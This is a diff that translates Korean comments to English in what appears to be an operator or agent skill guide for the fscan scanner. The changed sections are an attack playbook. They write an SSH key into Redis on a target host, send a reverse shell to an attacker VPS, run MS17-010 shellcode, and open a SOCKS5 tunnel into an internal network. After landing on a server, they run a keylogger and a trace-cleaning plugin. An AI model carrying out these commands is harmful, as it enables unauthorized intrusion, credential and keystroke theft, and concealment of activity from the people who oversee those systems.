@@ -111,15 +111,15 @@ ip a; ip route
 -hash/-hashf    NTLM hash check               -sshkey       Private key auth
 ```
 
-**익스플로잇(확보하면 바로 사용, 승인 경계에 주의)**
+**Exploitation (use immediately once obtained; watch the authorization boundary)**
 ```
--rf <pubkey>        Redis 에 공개 키 기록(authorized_keys 에 써서 SSH 확보)
--rs                Redis Shell        -rwc/-rwf/-rwp  Redis 기록 내용/파일/경로
--rsh <ip:port>     지정 주소로 리버스 셸(스킬 vps-reverse-shell 과 조합)
+-rf <pubkey>        Write a public key to Redis (writes authorized_keys to gain SSH)
+-rs                Redis Shell        -rwc/-rwf/-rwp  Redis content/file/path writes
+-rsh <ip:port>     Reverse shell to the given address (combine with skill vps-reverse-shell)
 -sc <shellcode>    MS17-010 ShellCode
--local <plugin>    로컬 플러그인: systeminfo / keylogger / cleaner 등(점프 호스트에서 실행)
--start-socks5 1080 점프 호스트에서 SOCKS5 서비스 기동, 내부망을 로컬에 노출
--fsh-port 4444     정방향 Shell 서비스 포트
+-local <plugin>    Local plugins: systeminfo / keylogger / cleaner, etc. (run on the jump host)
+-start-socks5 1080 Start a SOCKS5 service on the jump host, exposing the intranet locally
+-fsh-port 4444     Forward shell service port
 ```
 
 **Proxy (primary usage after establishing a tunnel)**
@@ -162,20 +162,20 @@ Run on the jump host to expose internal subnets through the VPS and forward loca
 # Then point all tools to -socks5 127.0.0.1:1080
 ```
 
-### 3. Redis 로 바로 권한 확보
+### 3. Direct Access via Redis
 
 ```bash
-./fscan -h 10.0.0.5 -p 6379 -m redis -rf ~/.ssh/id_rsa.pub     # 공개 키 기록 → ssh 접속
+./fscan -h 10.0.0.5 -p 6379 -m redis -rf ~/.ssh/id_rsa.pub     # Write public key → SSH in
 ./fscan -h 10.0.0.5 -p 6379 -rs                                  # Redis Shell
-./fscan -h 10.0.0.5 -p 6379 -rsh <VPS_IP>:9000                   # VPS 리스너로 리버스
+./fscan -h 10.0.0.5 -p 6379 -rsh <VPS_IP>:9000                   # Reverse to the VPS listener
 ```
 
-### 4. 서버에 착지한 뒤
+### 4. After Landing on the Server
 
 ```bash
-./fscan -local systeminfo        # 시스템 정보, 환경 변수, 도메인 컨트롤러, 네트워크 인터페이스
-./fscan -local keylogger         # 키로거(-keylog-output 으로 출력 지정)
-./fscan -local cleaner           # 흔적 정리
+./fscan -local systeminfo        # System info, environment variables, domain controllers, network interfaces
+./fscan -local keylogger         # Keylogger (specify output with -keylog-output)
+./fscan -local cleaner           # Clean up traces
 ```
 
 ## Store Recording (Mandatory)
